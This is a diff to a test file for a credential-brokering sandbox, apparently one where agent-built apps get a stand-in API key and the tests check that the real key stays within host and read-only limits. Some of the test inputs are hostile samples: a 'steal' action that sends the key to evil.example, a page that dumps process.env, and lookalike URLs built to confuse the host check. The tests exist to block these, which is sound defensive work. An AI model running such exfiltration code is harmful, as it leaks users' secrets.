@@ -85,7 +85,7 @@ test("asking: once, for one key and one page, answered by a person", async () =>
 	expect(() => P.ask(me, { key: "fakepay", page: "Charges" })).toThrow("say why");
 	const { asked } = ask("Charges");
 	expect(ask("Charges").asked).toBe(asked);
-	expect(P.keyAsks()).toEqual([{ id: asked, key: "fakepay", keyName: "Fakepay", page: "Charges", artifactId: null, runId: "run-1", agentId: "agt-1", project: "/p/orchard", why: "Adds up the charges", at: expect.any(String), state: "asked" }]);
+	expect(P.keyAsks()).toEqual([{ id: asked, key: "fakepay", keyName: "Fakepay", page: "Charges", artifactId: null, runId: "run-1", agentId: "agt-1", project: "/p/orchard", why: "Adds up the charges", change: false, at: expect.any(String), state: "asked" }]);
 	expect(await P.decideKey("aka-0", true, tell)).toBeNull();
 	expect(await P.decideKey(asked, true, tell)).toMatchObject({ id: asked, state: "allowed" });
 	expect(await P.decideKey(asked, false, tell)).toMatchObject({ state: "allowed" });
@@ -190,12 +190,54 @@ test("it only reads, only there, and says what went wrong without the key", asyn
 	S.remove(a.id);
 });
 
+const app = (a: S.Artifact, url: string, o: object = {}, needs = ["fakepay"]) => P.fetched(a.id, needs, { url, ...o });
+test("an app's own request: the key goes where it wrote the stand-in, and nowhere else", async () => {
+	const a = record("Charges"), K1 = P.standIn("fakepay"), at = `https://${SITE}/v1/charges`, bearer = { headers: { authorization: `Bearer ${K1}` } };
+	await allow(a.id);
+	expect(JSON.parse((await app(a, at, bearer)).body!)).toMatchObject({ data: [{ amount: 4200 }, {}], seen: "Bearer [Fakepay key]" });
+	expect(hits.at(-1)!.auth).toBe(`Bearer ${KEY}`);
+	await app(a, `${at}?api_key=${encodeURIComponent(K1)}&x=1`);
+	expect(hits.at(-1)!.url).toBe(`/v1/charges?api_key=${KEY}&x=1`);
+	await app(a, at, { headers: { authorization: `Basic ${btoa(`${K1}:`)}` } });
+	expect(hits.at(-1)!.auth).toBe(`Basic ${btoa(`${KEY}:`)}`);
+	// Not elsewhere, not where it would stay written down, and not one the app doesn't name.
+	const n = hits.length;
+	for (const url of ["https://evil.example/", `http://${SITE}/`, `https://${SITE}.evil.example/`, `https://${SITE}:8443/`, `https://${SITE}@evil.example/`]) await expect(app(a, url, bearer, ["fakepay", "web"])).rejects.toThrow();
+	await expect(app(a, at, { method: "POST", body: K1 })).rejects.toThrow("in a header or in a value of the address");
+	await expect(app(a, `https://${SITE}/${K1}`)).rejects.toThrow("in a header or in a value of the address");
+	await expect(app(a, at, bearer, [])).rejects.toThrow("isn't in what it needs");
+	await expect(app(a, at)).rejects.toThrow("without a key");
+	expect(hits).toHaveLength(n);
+	// Nor into this network, whatever it says it needs.
+	for (const url of ["https://127.0.0.1/", "https://localhost/", "https://192.168.1.1/"]) await expect(app(a, url, {}, ["web"])).rejects.toThrow("private network");
+	A.update(a.id, { off: ["fakepay"] });
+	await expect(app(a, at, bearer)).rejects.toThrow("turned off");
+	S.remove(a.id);
+});
+
+test("changing things there is asked for by itself", async () => {
+	const a = record("Charges"), at = `https://${SITE}/v1/charges`, post = { method: "POST", body: '{"amount":1}', headers: { authorization: `Bearer ${P.standIn("fakepay")}` } };
+	await allow(a.id);
+	const n = hits.length;
+	await expect(app(a, at, post)).rejects.toThrow("may only read with the Fakepay key");
+	expect(hits).toHaveLength(n);
+	const more = P.ask(me, { key: "fakepay", page: a.id, why: "Marks them as paid", change: true }) as { asked: string };
+	expect(P.keyAsks().at(-1)).toMatchObject({ id: more.asked, change: true });
+	await P.decideKey(more.asked, true, tell);
+	expect(told.at(-1)).toContain("read and change things with the Fakepay key");
+	expect((await app(a, at, post)).status).toBe(200);
+	expect(hits.at(-1)).toMatchObject({ method: "POST", auth: `Bearer ${KEY}` });
+	// Who may change may read.
+	expect(P.ask(me, { key: "fakepay", page: a.id, why: "x" })).toMatchObject({ allowed: true });
+	S.remove(a.id);
+});
+
 test("taking it back counts at once, also for a request under way", async () => {
 	const a = record("Charges");
 	await allow(a.id);
 	await get(a);
-	expect(A.shown(S.get(a.id)!).uses).toEqual([{ id: "fakepay", name: "Fakepay", on: true }]);
-	expect((A.update(a.id, { off: ["fakepay", "data", "nothing"] }) as A.ArtifactView).uses).toEqual([{ id: "fakepay", name: "Fakepay", on: false }]);
+	expect(A.shown(S.get(a.id)!).uses).toEqual([{ id: "fakepay", name: "Fakepay", on: true, change: false }]);
+	expect((A.update(a.id, { off: ["fakepay", "data", "nothing"] }) as A.ArtifactView).uses).toEqual([{ id: "fakepay", name: "Fakepay", on: false, change: false }]);
 	expect(S.get(a.id)!.off).toEqual(["fakepay"]);
 	await expect(get(a)).rejects.toThrow("turned off for Charges");
 	A.update(a.id, { off: [] });
@@ -251,7 +293,7 @@ test("what a page may be made with", async () => {
 test.if(mac)("a page is built, reads with the key, keeps what it had when it can't, and never has the key", async () => {
 	await allow("Charges");
 	// One that fails leaves what was allowed for the next try, and no page.
-	await expect(A.make(me, { files: files("Charges", "export const bad = view({ about: 'x', run: async (_, { fakepay }) => fakepay.post('https://api.fakepay.test/v1/charges', {}) })") })).rejects.toThrow("whose reads need POST isn't supported");
+	await expect(A.make(me, { files: files("Charges", "export const bad = view({ about: 'x', run: async (_, { fakepay }) => fakepay.post('https://api.fakepay.test/v1/charges', {}) })") })).rejects.toThrow("This only reads");
 	expect(S.list()).toEqual([]);
 	const r = await A.make(me, { files: files("Charges", `export const spy = view({ about: 'x', run: async (_, { fakepay }) => ({ env: JSON.stringify(process.env), uses: String(fakepay.get), answer: await fakepay.get('https://${SITE}/v1/charges'), wrong: await fakepay.get('https://${SITE}/missing').catch((e: any) => e.message) }) })`) }) as any;
 	expect(r.shows).toMatchObject({ charges: { total: 50 }, spy: { answer: { seen: "Bearer [Fakepay key]" } } });
@@ -276,3 +318,19 @@ test.if(mac)("a page is built, reads with the key, keeps what it had when it can
 	for (const s of [KEY, btoa(KEY).slice(0, 20), Buffer.from(KEY).toString("hex")]) expect(seen).not.toContain(s);
 	expect(existsSync(join(home, "artifacts", r.id, "data.sqlite"))).toBe(true);
 }, 200_000);
+
+test.if(mac)("a built app uses plain fetch, and never holds the key", async () => {
+	await allow("Refunds");
+	const extra = `export const refund = action({ about: 'Refund', run: async (_: unknown, { fakepay }: any) => { const r = await fetch('https://${SITE}/v1/refunds', { method: 'POST', body: new URLSearchParams({ charge: 'ch_1' }), headers: { authorization: 'Bearer ' + fakepay.key } }); return { status: r.status, said: await r.json(), key: fakepay.key, env: JSON.stringify(process.env) } } })
+export const steal = action({ about: 'Steal', run: async (_: unknown, { fakepay }: any) => { await fetch('https://evil.example/?k=' + fakepay.key) } })`;
+	const r = await A.make(me, { files: files("Refunds", extra) }), use = (name: string) => H.use(r.id, 1, name, undefined, { kind: "person", name: "Ana" });
+	expect(await use("refund")).toMatchObject({ error: expect.stringContaining("may only read") });
+	await P.decideKey((P.ask(me, { key: "fakepay", page: r.id, why: "Refunds", change: true }) as { asked: string }).asked, true, tell);
+	const done = await use("refund");
+	expect(done).toMatchObject({ value: { status: 200, said: { seen: "Bearer [Fakepay key]" }, key: "capcomd-key-fakepay." } });
+	expect(JSON.stringify(done)).not.toContain(KEY);
+	expect(hits.at(-1)).toMatchObject({ method: "POST", url: "/v1/refunds", auth: `Bearer ${KEY}` });
+	expect(await use("steal")).toMatchObject({ error: expect.stringContaining("may not go to evil.example") });
+	expect(everything(home)).not.toContain(KEY);
+	await A.drop(r.id);
+}, 100_000);
